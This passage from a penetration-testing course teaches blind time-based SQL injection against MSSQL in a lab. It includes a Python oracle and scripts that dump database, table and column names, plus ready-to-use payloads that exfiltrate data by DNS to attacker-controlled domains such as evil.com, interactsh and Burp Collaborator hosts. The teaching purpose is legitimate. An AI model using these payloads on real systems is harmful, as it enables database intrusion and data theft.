+<img class="md-image" src="../../assets/media/75/75d6c93760a9d315.webp" alt="Network tool showing HTTP GET request with User-Agent including SQL injection attempt and response with status 200 OK. Response time: 5,071 milliseconds." width="1600" height="494" loading="lazy" decoding="async" data-full="../../assets/media/75/75d6c93760a9d315.webp" data-caption="Network tool showing HTTP GET request with User-Agent including SQL injection attempt and response with status 200 OK. Response time: 5,071 milliseconds."></p>
+<p>We can use the same concept with any SQL query to verify whether it is <code>true</code> or <code>false</code>.</p>
+<h2 id="section-8-h2-2" class="anchored">Practice</h2>
+<p>In Python, we can script this like this. As this injection is <code>time-based</code>, you may have to play around with the value of <code>DELAY</code>. In above case, we used 1 second, but you may need more seconds depending on internet/VPN speeds. When it comes to <code>time-based</code> injections, the longer the delay is, the more accurate your results will be. For example, if you used a delay of <code>1 second</code>, and the server simply responded slowly on one request, you might think the injection caused the delay rather than the server just being slow. Of course, a longer delay will mean the dumping process takes longer, so this is a trade-off you need to consider.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment">#!/usr/bin/python3</span>
+
+<span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> time
+
+<span class="hljs-comment"># Define the length of time (in seconds) the server should</span>
+<span class="hljs-comment"># wait if `q` is `true`</span>
+DELAY = <span class="hljs-number">1</span>
+
+<span class="hljs-comment"># Evalutes `q` on the server side and returns `true` or `false`</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">q</span>):
+    start = time.<span class="hljs-title function_ invoke__">time</span>()
+    r = requests.<span class="hljs-title function_ invoke__">get</span>(
+        <span class="hljs-string">"http://SERVER_IP:8080/"</span>,
+        headers={<span class="hljs-string">"User-Agent"</span>: <span class="hljs-string">f"';IF(<span class="hljs-subst">{q}</span>) WAITFOR DELAY '0:0:<span class="hljs-subst">{DELAY}</span>'--"</span>}
+    )
+    <span class="hljs-keyword">return</span> time.<span class="hljs-title function_ invoke__">time</span>() - start &gt; DELAY
+
+<span class="hljs-comment"># Verify that the oracle works by checking if the correct</span>
+<span class="hljs-comment"># values are returned for queries `1=1` and `1=0`</span>
+<span class="hljs-keyword">assert</span> oracle(<span class="hljs-string">"1=1"</span>)
+<span class="hljs-keyword">assert</span> <span class="hljs-keyword">not</span> oracle(<span class="hljs-string">"1=0"</span>)
+</code></pre></div><h2 id="section-8-h2-3" class="anchored">Question</h2>
+<p>Use the oracle to figure out what the <code>fifth letter of db_name()</code> is (Hint: it is a lowercase letter). You can use the following query as a base:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">(<span class="hljs-keyword">select</span> <span class="hljs-built_in">substring</span>(db_name(), <span class="hljs-number">5</span>, <span class="hljs-number">1</span>)) <span class="hljs-operator">=</span> <span class="hljs-string">'a'</span>
+</code></pre></div></div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Data Extraction<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-9-h2-1" class="anchored">Enumerating Database Name</h2>
+<p>In the example of <code>Aunt Maria's Donuts</code>, we went straight to dumping out <code>maria's</code> password. However, this involved guessing the name of the password column and assuming we were selecting from the users table. In this case, we don't know anything about the query being run except that it involves the <code>User-Agent</code>.</p>
+<p>Therefore, we want to enumerate the databases/tables/columns first and then look at what could be worth dumping. The first thing we want to do is dump out the <code>name</code> of the <code>database</code> we are in. Let's expand the script with the following function which will allow us to dump the value of a <code>number</code> (less than 256) and then call it to get the value of <code>LEN(DB_NAME())</code>.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Dump a number</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">dumpNumber</span>(<span class="hljs-params">q</span>):
+    length = <span class="hljs-number">0</span>
+    <span class="hljs-keyword">for</span> p <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">7</span>):
+        <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"(<span class="hljs-subst">{q}</span>)&amp;<span class="hljs-subst">{<span class="hljs-number">2</span>**p}</span>&gt;0"</span>):
+            length |= <span class="hljs-number">2</span>**p
+    <span class="hljs-keyword">return</span> length
+
+db_name_length = dumpNumber(<span class="hljs-string">"LEN(DB_NAME())"</span>)
+<span class="hljs-built_in">print</span>(db_name_length)
+</code></pre></div><p>When dealing with <code>time-based</code> injections, the algorithms we discussed in the <code>Optimizing</code> section show their worth: running <code>7</code> queries with <code>bisection</code> or <code>SQL-anding</code> might take <code>7 seconds</code>, versus the <code>100+ seconds</code> it could take if we used a simple loop. This is already a difference of <code>minutes</code> just for dumping a single character! In this case, we chose to use <code>SQL-Anding</code> again, but if you'd prefer to use a different algorithm feel free. As this is a <code>time-based</code> injection, results will, unfortunately, come much slower than in the <code>boolean-based</code> example, but after a couple of seconds, we should get an answer.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python .\poc.py
+8
+</code></pre></div><p>Knowing the length of <code>DB_NAME()</code> we can dump the string value. Make sure to replace the call to <code>dumpLength</code> with the value so we don't run it again.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">db_name_length = <span class="hljs-number">8</span> <span class="hljs-comment"># dumpNumber("LEN(DB_NAME())")</span>
+<span class="hljs-comment"># print(db_name_length)</span>
+
+<span class="hljs-comment"># Dump a string</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">dumpString</span>(<span class="hljs-params">q, length</span>):
+    val = <span class="hljs-string">""</span>
+    <span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">1</span>, length + <span class="hljs-number">1</span>):
+        c = <span class="hljs-number">0</span>
+        <span class="hljs-keyword">for</span> p <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">7</span>):
+            <span class="hljs-keyword">if</span> oracle(<span class="hljs-string">f"ASCII(SUBSTRING((<span class="hljs-subst">{q}</span>),<span class="hljs-subst">{i}</span>,1))&amp;<span class="hljs-subst">{<span class="hljs-number">2</span>**p}</span>&gt;0"</span>):
+                c |= <span class="hljs-number">2</span>**p
+        val += <span class="hljs-built_in">chr</span>(c)
+    <span class="hljs-keyword">return</span> val
+
+db_name = dumpString(<span class="hljs-string">"DB_NAME()"</span>, db_name_length)
+<span class="hljs-built_in">print</span>(db_name)
+</code></pre></div><p>Running the script once again we should get the name of the database.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python .\poc.py
+digcraft
+</code></pre></div><h2 id="section-9-h2-2" class="anchored">Enumerating Table Names</h2>
+<p>Now we know we are executing queries in the <code>digcraft</code> database. Next, let's figure out what tables are available. First, we need to dump the number of tables. The query we need to run looks like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> <span class="hljs-built_in">COUNT</span>(<span class="hljs-operator">*</span>) <span class="hljs-keyword">FROM</span> information_schema.tables <span class="hljs-keyword">WHERE</span> TABLE_CATALOG<span class="hljs-operator">=</span><span class="hljs-string">'digcraft'</span>;
+</code></pre></div><p>We can get this value with our script like this:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">num_tables = dumpNumber(<span class="hljs-string">"SELECT COUNT(*) FROM information_schema.tables WHERE TABLE_CATALOG='digcraft'"</span>)
+<span class="hljs-built_in">print</span>(num_tables)
+</code></pre></div><p>The answer should be <code>2</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python .\poc.py
+2
+</code></pre></div><p>Let's get the length of each table, and then dump the name. This query will look pretty ugly because MSSQL doesn't have <code>OFFSET/LIMIT</code> like MySQL for example. Here we are dumping the <code>length</code> of one <code>table_name</code>, ordering the results by <code>table_name</code>, offset by 0 rows. We set the offset to <code>1</code> to dump the second table.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">select</span> LEN(table_name) <span class="hljs-keyword">from</span> information_schema.tables <span class="hljs-keyword">where</span> table_catalog<span class="hljs-operator">=</span><span class="hljs-string">'digcraft'</span> <span class="hljs-keyword">order</span> <span class="hljs-keyword">by</span> table_name <span class="hljs-keyword">offset</span> <span class="hljs-number">0</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">fetch</span> next <span class="hljs-number">1</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">only</span>;
+</code></pre></div><p>Let's add a loop to our script (don't forget to comment out other queries to save time). We'll dump the length of the <code>i^th</code> table's name and then their string value one after another.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(num_tables):
+    table_name_length = dumpNumber(<span class="hljs-string">f"select LEN(table_name) from information_schema.tables where table_catalog='digcraft' order by table_name offset <span class="hljs-subst">{i}</span> rows fetch next 1 rows only"</span>)
+    <span class="hljs-built_in">print</span>(table_name_length)
+    table_name = dumpString(<span class="hljs-string">f"select table_name from information_schema.tables where table_catalog='digcraft' order by table_name offset <span class="hljs-subst">{i}</span> rows fetch next 1 rows only"</span>, table_name_length)
+    <span class="hljs-built_in">print</span>(table_name)
+</code></pre></div><p>Running this should give us the names of both tables.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python .\poc.py
+4
+flag
+10
+userAgents
+</code></pre></div><h2 id="section-9-h2-3" class="anchored">Enumerating Column Names</h2>
+<p>Out of the two tables, <code>flag</code> is the more interesting one to us here. Let's figure out what columns it has so we can start dumping data. The queries to do this will look very similar to the ones for the last one.</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-comment">-- Get the number of columns in the 'flag' table</span>
+<span class="hljs-keyword">select</span> <span class="hljs-built_in">count</span>(column_name) <span class="hljs-keyword">from</span> INFORMATION_SCHEMA.columns <span class="hljs-keyword">where</span> table_name<span class="hljs-operator">=</span><span class="hljs-string">'flag'</span> <span class="hljs-keyword">and</span> table_catalog<span class="hljs-operator">=</span><span class="hljs-string">'digcraft'</span>;
+
+<span class="hljs-comment">-- Get the length of the first column name in the 'flag' table</span>
+<span class="hljs-keyword">select</span> LEN(column_name) <span class="hljs-keyword">from</span> INFORMATION_SCHEMA.columns <span class="hljs-keyword">where</span> table_name<span class="hljs-operator">=</span><span class="hljs-string">'flag'</span> <span class="hljs-keyword">and</span> table_catalog<span class="hljs-operator">=</span><span class="hljs-string">'digcraft'</span> <span class="hljs-keyword">order</span> <span class="hljs-keyword">by</span> column_name <span class="hljs-keyword">offset</span> <span class="hljs-number">0</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">fetch</span> next <span class="hljs-number">1</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">only</span>;
+
+<span class="hljs-comment">-- Get the value of the first column name in the 'flag' table</span>
+<span class="hljs-keyword">select</span> column_name <span class="hljs-keyword">from</span> INFORMATION_SCHEMA.columns <span class="hljs-keyword">where</span> table_name<span class="hljs-operator">=</span><span class="hljs-string">'flag'</span> <span class="hljs-keyword">and</span> table_catalog<span class="hljs-operator">=</span><span class="hljs-string">'digcraft'</span> <span class="hljs-keyword">order</span> <span class="hljs-keyword">by</span> column_name <span class="hljs-keyword">offset</span> <span class="hljs-number">0</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">fetch</span> next <span class="hljs-number">1</span> <span class="hljs-keyword">rows</span> <span class="hljs-keyword">only</span>;
+</code></pre></div><p>We can copy the for-loop from above and update the queries with the ones described just above to dump out the column names:</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python">num_columns = dumpNumber(<span class="hljs-string">"select count(column_name) from INFORMATION_SCHEMA.columns where table_name='flag' and table_catalog='digcraft'"</span>)
+<span class="hljs-built_in">print</span>(num_columns)
+
+<span class="hljs-keyword">for</span> i <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(num_columns):
+    column_name_length = dumpNumber(<span class="hljs-string">f"select LEN(column_name) from INFORMATION_SCHEMA.columns where table_name='flag' and table_catalog='digcraft' order by column_name offset <span class="hljs-subst">{i}</span> rows fetch next 1 rows only"</span>)
+    <span class="hljs-built_in">print</span>(column_name_length)
+    column_name = dumpString(<span class="hljs-string">f"select column_name from INFORMATION_SCHEMA.columns where table_name='flag' and table_catalog='digcraft' order by column_name offset <span class="hljs-subst">{i}</span> rows fetch next 1 rows only"</span>, column_name_length)
+    <span class="hljs-built_in">print</span>(column_name)
+</code></pre></div><p>And from the output, we find the name of the single column in the <code>flag</code> table.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python .\poc.py
+1
+4
+flag
+</code></pre></div><p>At this point we know:</p>
+<ul>
+<li>We are in the <code>digcraft</code> database</li>
+<li>There are <code>2</code> tables:
+<ul>
+<li><code>flag</code></li>
+<li><code>userAgents</code></li>
+</ul>
+</li>
+<li>The <code>flag</code> table has <code>1</code> column:
+<ul>
+<li><code>flag</code></li>
+</ul>
+</li>
+</ul>
+<h2 id="section-9-h2-4" class="anchored">Further Enumeration</h2>
+<p>We can keep going with the technique from this section to dump out all the values from these tables. For this section's interactive portion you will need to adapt the script to find the number of rows in <code>flag</code>, dump out the values (of the <code>flag</code> column), and then submit the value as the answer.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Out-of-Band DNS<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-10-h2-1" class="anchored">Theory</h2>
+<p>If conditions permit, we may be able to use <code>DNS exfiltration</code>. This is where we get the target server to send a DNS request to a server we control, with data (encoded) as a <code>subdomain</code>. For example, if we controlled <code>evil.com</code> we could get the target server to send a DNS request to <code>736563726574.evil.com</code> and then check the logs. In this example, we extracted the value <code>secret</code> hex-encoded as <code>736563726574</code>.</p>
+<p><code>DNS exfiltration</code> is not specific to <code>time-based</code> SQL injections, however, it may be more useful in this case as <code>time-based</code> injections take much longer than <code>boolean-based</code>, are not always accurate, and sometimes are just plain impossible. It's always a good idea to include testing for DNS exfiltration in your <code>methodology</code>, as you may miss a blind injection vulnerability otherwise (for example if nothing is returned and the query is run synchronously leading to no delay in response time).</p>
+<h2 id="section-10-h2-2" class="anchored">Techniques</h2>
+<p>The specific techniques vary for the different SQL languages, in <code>MSSQL</code> specifically here are some ways. They all require different permissions, so they may not work in all cases. In all these payloads, <code>SELECT 1234</code> is a placeholder for whatever information it is you want to exfiltrate. In our specific example of <code>Digcraft Hosting</code>, the flag is what we want to target. <code>YOUR.DOMAIN</code> should be replaced with a domain you control so you can read the exfiltrated data out of the DNS logs. We'll go over this more specifically further down in the section.</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th>SQL Function</th>
+<th>SQL Query</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>master..xp_dirtree</code></td>
+<td><code>DECLARE @T varchar(1024);SELECT @T=(SELECT 1234);EXEC('master..xp_dirtree "\\'+@T+'.YOUR.DOMAIN\\x"');</code></td>
+</tr>
+<tr>
+<td><code>master..xp_fileexist</code></td>
+<td><code>DECLARE @T VARCHAR(1024);SELECT @T=(SELECT 1234);EXEC('master..xp_fileexist "\\'+@T+'.YOUR.DOMAIN\\x"');</code></td>
+</tr>
+<tr>
+<td><code>master..xp_subdirs</code></td>
+<td><code>DECLARE @T VARCHAR(1024);SELECT @T=(SELECT 1234);EXEC('master..xp_subdirs "\\'+@T+'.YOUR.DOMAIN\\x"');</code></td>
+</tr>
+<tr>
+<td><code>sys.dm_os_file_exists</code></td>
+<td><code>DECLARE @T VARCHAR(1024);SELECT @T=(SELECT 1234);SELECT * FROM sys.dm_os_file_exists('\\'+@T+'.YOUR.DOMAIN\x');</code></td>
+</tr>
+<tr>
+<td><code>fn_trace_gettable</code></td>
+<td><code>DECLARE @T VARCHAR(1024);SELECT @T=(SELECT 1234);SELECT * FROM fn_trace_gettable('\\'+@T+'.YOUR.DOMAIN\x.trc',DEFAULT);</code></td>
+</tr>
+<tr>
+<td><code>fn_get_audit_file</code></td>
+<td><code>DECLARE @T VARCHAR(1024);SELECT @T=(SELECT 1234);SELECT * FROM fn_get_audit_file('\\'+@T+'.YOUR.DOMAIN\',DEFAULT,DEFAULT);</code></td>
+</tr>
+</tbody>
+</table></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Notice how in all of the above payloads we start by declaring <code>@T</code> as <code>VARCHAR</code> then add our query within it, and then we add it to the domain. This will become handy later on when we want to split <code>@T</code> into multiple strings so it fits as a sub-domain. It is also useful to ensure whatever result we get is a string, otherwise it may break our query.</p>
+    </div>
+</div>
+<h2 id="section-10-h2-3" class="anchored">Limitations</h2>
+<p>The characters which can be used in domain names are (basically) limited to numbers and letters. In addition to this, labels (the part between dots) can be a maximum of <code>63</code> characters long, and the entire domain can be a maximum of <code>253</code> characters long. To deal with these limitations, it may be necessary to <code>split</code> up data into multiple exfiltration requests, as well as <code>encode</code> data into hex or base64 for example.</p>
+<p>To bypass this limitation, we can replace the <code>@T</code> declaration at the beginning of the above payloads with the following query to ensure the result of the query defined within <code>@T</code> gets encoded and split into <code>2</code> strings shorter than <code>63</code> characters:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@T</span> <span class="hljs-type">VARCHAR</span>(MAX); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@A</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@B</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@T</span><span class="hljs-operator">=</span><span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARCHAR</span>(MAX), <span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARBINARY</span>(MAX), flag), <span class="hljs-number">1</span>) <span class="hljs-keyword">from</span> flag; <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@A</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span>,<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@B</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span><span class="hljs-operator">+</span><span class="hljs-number">63</span>,<span class="hljs-number">63</span>);
+</code></pre></div><p>The payload basically uses an SQL query that declares the variable <code>@T</code>, <code>@A</code>, and <code>@B</code>, then selects <code>flag</code> from the <code>flag</code> table into <code>@T</code>, split the result to <code>@A</code> and <code>@B</code>, and finally tries to access a URL <code>@A</code>.<code>@B</code>.<code>OUR_URL</code> which we can read through our DNS history.</p>
+<p>A final payload example would look like the following:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@T</span> <span class="hljs-type">VARCHAR</span>(MAX); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@A</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@B</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@T</span><span class="hljs-operator">=</span><span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARCHAR</span>(MAX), <span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARBINARY</span>(MAX), flag), <span class="hljs-number">1</span>) <span class="hljs-keyword">from</span> flag; <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@A</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span>,<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@B</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span><span class="hljs-operator">+</span><span class="hljs-number">63</span>,<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">FROM</span> fn_get_audit_file(<span class="hljs-string">'\\'</span><span class="hljs-operator">+</span><span class="hljs-variable">@A</span><span class="hljs-operator">+</span><span class="hljs-string">'.'</span><span class="hljs-operator">+</span><span class="hljs-variable">@B</span><span class="hljs-operator">+</span><span class="hljs-string">'.YOUR.DOMAIN\'</span>,<span class="hljs-keyword">DEFAULT</span>,<span class="hljs-keyword">DEFAULT</span>);
+</code></pre></div><h2 id="section-10-h2-4" class="anchored">Interact.sh</h2>
+<p>Interactsh (<a href="https://github.com/projectdiscovery/interactsh" target="_blank" rel="noopener noreferrer">Github</a>) is an open-source tool you can use for detecting OOB interactions including DNS requests. It works on both Linux and Windows.</p>
+<p>You can use the in-browser version by visiting <a href="https://app.interactsh.com" target="_blank" rel="noopener noreferrer">https://app.interactsh.com</a>. It might take a couple of seconds to load up, but once it's ready there will be a domain you can copy to your clipboard.</p>
+<p><img class="md-image" src="../../assets/media/58/58994dee502416fe.webp" alt="Interface showing a URL with a copy icon highlighted." width="595" height="263" loading="lazy" decoding="async" data-full="../../assets/media/58/58994dee502416fe.webp" data-caption="Interface showing a URL with a copy icon highlighted."></p>
+<p>As an example, we can enter the following payload (from the list above) into the <code>User-Agent</code> vulnerability, which will exfiltrate the flag (hex-encoded) in only one request!</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';DECLARE @T VARCHAR(MAX);DECLARE @A VARCHAR(63);DECLARE @B VARCHAR(63);SELECT @T=CONVERT(VARCHAR(MAX), CONVERT(VARBINARY(MAX), flag), 1) FROM flag;SELECT @A=SUBSTRING(@T,3,63);SELECT @B=SUBSTRING(@T,3+63,63);EXEC('</span>master..xp_subdirs "\\'+@A+'.'+@B+'.cegs9f52vtc0000z2jt0g8ecwzwyyyyyb.oast.fun\x"<span class="hljs-string">');--
+</span></code></pre></div><p>After submitting the payload, a handful of DNS requests should show up in the web app. Clicking on the most recent one will show further details and in this case the (hex-encoded) flag which we exfiltrated!</p>
+<p><img class="md-image" src="../../assets/media/49/49ffd3c2fd87e1c9.webp" alt="Interface showing DNS request and response details with a highlighted question section." width="1044" height="719" loading="lazy" decoding="async" data-full="../../assets/media/49/49ffd3c2fd87e1c9.webp" data-caption="Interface showing DNS request and response details with a highlighted question section."></p>
+<p>Alternatively, there is a command-line variant that you can download from the GitHub releases <a href="https://github.com/projectdiscovery/interactsh/releases/" target="_blank" rel="noopener noreferrer">page</a>. Here's an example of the same payload (running on Linux).</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">./interactsh-client 
+
+    _       __                       __       __  
+   (_)___  / /____  _________ ______/ /______/ /_ 
+  / / __ \/ __/ _ \/ ___/ __ '/ ___/ __/ ___/ __ \
+ / / / / / /_/  __/ /  / /_/ / /__/ /_(__  ) / / /
+/_/_/ /_/\__/\___/_/   \__,_/\___/\__/____/_/ /_/ 1.0.7
+
+                projectdiscovery.io
+
+[WRN] Use with caution. You are responsible for your actions
+[WRN] Developers assume no liability and are not responsible for any misuse or damage.
+[INF] Listing 1 payload for OOB Testing
+[INF] cegpcd2um5n3opvt0u30yep71yuz9as8k.oast.online
+[cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:24
+[cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:24
+[&lt;SNIP&gt;cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:24
+[&lt;SNIP&gt;cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:25
+[&lt;SNIP&gt;&lt;SNIP&gt;cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:25
+[&lt;SNIP&gt;&lt;SNIP&gt;cegpcd2um5n3opvt0u30yep71yuz9as8k] Received DNS interaction (A) from &lt;SNIP&gt; at 2022-12-20 11:02:25
+</code></pre></div><h2 id="section-10-h2-5" class="anchored">Burp Collaborator</h2>
+<p><a href="https://portswigger.net/burp/pro" target="_blank" rel="noopener noreferrer">Burpsuite Professional</a> has a built-in OOB interactions client called <code>Burp Collaborator</code>. It also works on both Linux and Windows but is of course paid. You can launch the client through the <code>Burp &gt; Burp Collaborator Client</code> menu.</p>
+<p><img class="md-image" src="../../assets/media/27/2775c0013f3587b5.webp" alt="Burp Suite interface with 'Burp' menu open, highlighting 'Burp Collaborator client' option." width="665" height="256" loading="lazy" decoding="async" data-full="../../assets/media/27/2775c0013f3587b5.webp" data-caption="Burp Suite interface with 'Burp' menu open, highlighting 'Burp Collaborator client' option."></p>
+<p>Once the client has launched, you can copy your domain to the clipboard with the highlighted button.</p>
+<p><img class="md-image" src="../../assets/media/00/007d00b6289bf141.webp" alt="Burp Collaborator client interface with 'Copy to clipboard' button highlighted for generating payloads." width="723" height="391" loading="lazy" decoding="async" data-full="../../assets/media/00/007d00b6289bf141.webp" data-caption="Burp Collaborator client interface with 'Copy to clipboard' button highlighted for generating payloads."></p>
+<p>To demonstrate, we used the generated domain with the payload from above slightly modified to exfiltrate the flag. Burp Collaborator won't let us do <code>@A.@B.xxx.burpcollaborator.net</code>, so this payload sends two requests instead (<code>@A.xxx.burpcollaborator.net</code> and <code>@B.xxx.burpcollaborator.net</code>).</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';DECLARE @T VARCHAR(MAX);DECLARE @A VARCHAR(63);DECLARE @B VARCHAR(63);SELECT @T=CONVERT(VARCHAR(MAX), CONVERT(VARBINARY(MAX), flag), 1) FROM flag;SELECT @A=SUBSTRING(@T,3,63);SELECT @B=SUBSTRING(@T,3+63,63);EXEC('</span>master..xp_subdirs "\\'+@A+'.fgz790y9hgm95es50u9vfld51w7mvb.burpcollaborator.net\x"<span class="hljs-string">');EXEC('</span>master..xp_subdirs "\\'+@B+'.fgz790y9hgm95es50u9vfld51w7mvb.burpcollaborator.net\x"<span class="hljs-string">');--
+</span></code></pre></div><p>Although it takes a little bit longer, it works:</p>
+<p><img class="md-image" src="../../assets/media/d8/d8d7ca40c472cb9d.webp" alt="Poll Collaborator interactions table showing DNS lookups with a highlighted description of a DNS query received by the Collaborator server." width="874" height="447" loading="lazy" decoding="async" data-full="../../assets/media/d8/d8d7ca40c472cb9d.webp" data-caption="Poll Collaborator interactions table showing DNS lookups with a highlighted description of a DNS query received by the Collaborator server."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: Out-of-Band DNS exfiltration is <code>not unique to SQL injections</code>, but may also be used with other blind attacks to extract data or commands output, such as <code>blind XXE</code> (eXternal XML Entities) or blind <code>command injection</code>.</p>
+    </div>
+</div>
+<h2 id="section-10-h2-6" class="anchored">Using a Custom DNS Record</h2>
+<p>The above two examples with <code>Interact.sh</code> and <code>Burp Collaborator</code> showed how this attack can be carried over the internet using the DNS/domain logging services provided by them. DNS Out-of-band data exfiltration is also possible when pentesting any organization's local network, and can be performed locally without going over the internet if we had access to the organization's local DNS server. Furthermore, we may still carry the attack over the internet without relying on <code>Interact.sh</code> and <code>Burp Collaborator</code> by creating a custom DNS record with any ISP or DNS authority, as we will show below.</p>
+<p>The VM below has a DNS server setup that allows us to add new domain names, which simulates a DNS authority in real-life that we would use to add new DNS records/domains.</p>
